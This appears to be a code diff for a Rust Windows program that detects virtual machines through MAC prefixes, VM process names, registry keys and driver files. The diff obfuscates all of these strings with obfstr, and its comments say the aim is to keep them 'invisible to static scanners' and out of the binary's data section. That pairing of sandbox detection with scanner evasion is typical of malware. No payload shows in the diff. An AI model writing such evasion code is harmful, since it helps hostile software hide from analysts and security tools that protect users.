@@ -34,6 +34,7 @@ use std::fs;
 use log::{info, warn, debug};
 use winreg::enums::*;
 use winreg::RegKey;
+use obfstr::obfstr;
 
 /// VM detection result
 #[derive(Debug, Clone)]
@@ -61,60 +62,67 @@ pub enum VmType {
     Unknown,
 }
 
-/// Hardware artifacts that indicate VMs
-const VM_MAC_PREFIXES: [&str; 6] = [
-    "00:0C:29", // VMware
-    "00:50:56", // VMware
-    "08:00:27", // VirtualBox
-    "00:1C:14", // VMware
-    "00:15:5D", // Hyper-V
-    "52:54:00", // QEMU/KVM
-];
+/// Returns VM MAC prefixes — generated at runtime via obfstr (invisible to static scanners)
+fn vm_mac_prefixes() -> Vec<String> {
+    vec![
+        obfstr!("00:0C:29").to_string(),  // VMware
+        obfstr!("00:50:56").to_string(),  // VMware
+        obfstr!("08:00:27").to_string(),  // VirtualBox
+        obfstr!("00:1C:14").to_string(),  // VMware
+        obfstr!("00:15:5D").to_string(),  // Hyper-V
+        obfstr!("52:54:00").to_string(),  // QEMU/KVM
+    ]
+}
 
-/// VM-related processes
-const VM_PROCESSES: [&str; 15] = [
-    "vmtoolsd.exe",
-    "vmwaretray.exe",
-    "vmwareuser.exe",
-    "vboxservice.exe",
-    "vboxtray.exe",
-    "xenservice.exe",
-    "qemu-ga.exe",
-    "vmsrvc.exe",
-    "vmusrvc.exe",
-    "prl_tools.exe",
-    "prl_cc.exe",
-    "sharedintapp.exe",
-    "vmwareservice.exe",
-    "vboxservice.exe",
-    "vboxtray.exe",
-];
+/// Returns VM process names — runtime only, not in PE .rdata
+fn vm_processes() -> Vec<String> {
+    vec![
+        obfstr!("vmtoolsd.exe").to_string(),
+        obfstr!("vmwaretray.exe").to_string(),
+        obfstr!("vmwareuser.exe").to_string(),
+        obfstr!("vboxservice.exe").to_string(),
+        obfstr!("vboxtray.exe").to_string(),
+        obfstr!("xenservice.exe").to_string(),
+        obfstr!("qemu-ga.exe").to_string(),
+        obfstr!("vmsrvc.exe").to_string(),
+        obfstr!("vmusrvc.exe").to_string(),
+        obfstr!("prl_tools.exe").to_string(),
+        obfstr!("prl_cc.exe").to_string(),
+        obfstr!("sharedintapp.exe").to_string(),
+        obfstr!("vmwareservice.exe").to_string(),
+    ]
+}
 
-/// VM-related registry keys to check
-const VM_REGISTRY_KEYS: [(&str, &str); 8] = [
-    ("SOFTWARE\\VMware, Inc.\\VMware Tools", "VMware"),
-    ("SOFTWARE\\Oracle\\VirtualBox Guest Additions", "VirtualBox"),
-    ("SOFTWARE\\Microsoft\\Virtual Machine\\Guest\\Parameters", "Hyper-V"),
-    ("HARDWARE\\DEVICEMAP\\Scsi\\Scsi Port 0\\Scsi Bus 0\\Target Id 0\\Logical Unit Id 0", "Check Identifier"),
-    ("SYSTEM\\CurrentControlSet\\Services\\VBoxGuest", "VirtualBox"),
-    ("SYSTEM\\CurrentControlSet\\Services\\VBoxMouse", "VirtualBox"),
-    ("SYSTEM\\CurrentControlSet\\Services\\VBoxSF", "VirtualBox"),
-    ("SYSTEM\\CurrentControlSet\\Services\\VBoxVideo", "VirtualBox"),
-];
+/// Returns VM registry keys — runtime only, not in PE .rdata
+fn vm_registry_keys() -> Vec<(String, String)> {
+    vec![
+        (obfstr!("SOFTWARE\\VMware, Inc.\\VMware Tools").to_string(),                                        obfstr!("VMware").to_string()),
+        (obfstr!("SOFTWARE\\Oracle\\VirtualBox Guest Additions").to_string(),                                 obfstr!("VirtualBox").to_string()),
+        (obfstr!("SOFTWARE\\Microsoft\\Virtual Machine\\Guest\\Parameters").to_string(),                      obfstr!("Hyper-V").to_string()),
+        (obfstr!("HARDWARE\\DEVICEMAP\\Scsi\\Scsi Port 0\\Scsi Bus 0\\Target Id 0\\Logical Unit Id 0").to_string(), obfstr!("Check Identifier").to_string()),
+        (obfstr!("SYSTEM\\CurrentControlSet\\Services\\VBoxGuest").to_string(),                               obfstr!("VirtualBox").to_string()),
+        (obfstr!("SYSTEM\\CurrentControlSet\\Services\\VBoxMouse").to_string(),                               obfstr!("VirtualBox").to_string()),
+        (obfstr!("SYSTEM\\CurrentControlSet\\Services\\VBoxSF").to_string(),                                  obfstr!("VirtualBox").to_string()),
+        (obfstr!("SYSTEM\\CurrentControlSet\\Services\\VBoxVideo").to_string(),                               obfstr!("VirtualBox").to_string()),
+    ]
+}
 
-/// VM-related files
-const VM_FILES: [(&str, &str); 10] = [
-    ("C:\\Windows\\System32\\drivers\\vmmouse.sys", "VMware"),
-    ("C:\\Windows\\System32\\drivers\\vmhgfs.sys", "VMware"),
-    ("C:\\Windows\\System32\\drivers\\VBoxMouse.sys", "VirtualBox"),
-    ("C:\\Windows\\System32\\drivers\\VBoxGuest.sys", "VirtualBox"),
-    ("C:\\Windows\\System32\\drivers\\VBoxSF.sys", "VirtualBox"),
-    ("C:\\Windows\\System32\\drivers\\VBoxVideo.sys", "VirtualBox"),
-    ("C:\\Windows\\System32\\vboxdisp.dll", "VirtualBox"),
-    ("C:\\Windows\\System32\\vboxhook.dll", "VirtualBox"),
-    ("C:\\Windows\\System32\\vboxogl.dll", "VirtualBox"),
-    ("C:\\Windows\\System32\\Drivers\\Vmmouse.sys", "VMware"),
-];
+/// Returns VM file paths — runtime only, not in PE .rdata
+fn vm_files() -> Vec<(String, String)> {
+    vec![
+        (obfstr!("C:\\Windows\\System32\\drivers\\vmmouse.sys").to_string(),  obfstr!("VMware").to_string()),
+        (obfstr!("C:\\Windows\\System32\\drivers\\vmhgfs.sys").to_string(),   obfstr!("VMware").to_string()),
+        (obfstr!("C:\\Windows\\System32\\drivers\\VBoxMouse.sys").to_string(), obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\drivers\\VBoxGuest.sys").to_string(), obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\drivers\\VBoxSF.sys").to_string(),    obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\drivers\\VBoxVideo.sys").to_string(), obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\vboxdisp.dll").to_string(),           obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\vboxhook.dll").to_string(),           obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\vboxogl.dll").to_string(),            obfstr!("VirtualBox").to_string()),
+        (obfstr!("C:\\Windows\\System32\\Drivers\\Vmmouse.sys").to_string(),   obfstr!("VMware").to_string()),
+    ]
+}
+
 
 // =============================================================================
 // SILENT DETECTION FUNCTIONS — NO CHILD PROCESSES
@@ -202,7 +210,7 @@ fn check_vm_processes() -> (bool, Option<VmType>, Vec<String>) {
                 let proc_name = String::from_utf16_lossy(&entry.szExeFile[..name_len])
                     .to_lowercase();
                 
-                for vm_proc in VM_PROCESSES.iter() {
+                for vm_proc in vm_processes().iter() {
                     if proc_name == vm_proc.to_lowercase() {
                         found.push(vm_proc.to_string());
                         
@@ -238,7 +246,7 @@ fn check_vm_processes() -> (bool, Option<VmType>, Vec<String>) {
 fn check_vm_files() -> (bool, Vec<String>) {
     let mut found: Vec<String> = Vec::new();
 
-    for (path, vm_name) in VM_FILES.iter() {
+    for (path, vm_name) in vm_files().iter() {
         if fs::metadata(path).is_ok() {
             found.push(format!("{} ({})", path, vm_name));
         }
@@ -253,7 +261,7 @@ fn check_vm_registry() -> (bool, Option<VmType>, Vec<String>) {
     let mut found: Vec<String> = Vec::new();
     let mut vm_type: Option<VmType> = None;
     
-    for (key_path, label) in VM_REGISTRY_KEYS.iter() {
+    for (key_path, label) in vm_registry_keys().iter() {
         if hklm.open_subkey(key_path).is_ok() {
             found.push(format!("Registry: {} ({})", key_path, label));
             
